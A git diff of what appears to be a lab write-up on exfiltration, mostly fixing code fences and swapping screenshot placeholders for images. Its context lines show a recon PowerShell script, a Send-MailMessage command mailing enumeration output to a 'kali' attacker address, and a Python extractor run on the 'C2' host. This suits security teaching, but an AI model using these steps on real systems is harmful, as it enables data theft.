@@ -201,7 +201,7 @@ powershell C:\Users\champuser\Downloads\recon.ps1
 
 ### 5.3 Transfer and C2-Side Verification
 
-```
+
 # Transfer command on attacker side
 
 ```
@@ -225,6 +225,7 @@ Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "enum
 
 # Decompression + integrity check on C2, 
 
+```
 cat > /tmp/extract_smtp.py << 'EOF'
 from email import message_from_string
 import os
@@ -260,13 +261,18 @@ for part in msg.walk():
 
 print(f"Done. Extracted {saved} attachments.")
 EOF
+```
+
+<img width="296" height="366" alt="image" src="https://github.com/user-attachments/assets/d957e5af-ed25-40b1-b176-84b0d784f3e7" />
+
 
 # Run script
 
+```
 sudo python3 /tmp/extract_smtp.py
 ```
 
-&#91;SCREENSHOT: files listed after extraction on C2\] \[SCREENSHOT: contents of one extracted file\]
+<img width="552" height="99" alt="image" src="https://github.com/user-attachments/assets/779e78fa-12a0-4d99-9633-2d69c73a6d0d" />
 
 ---
 
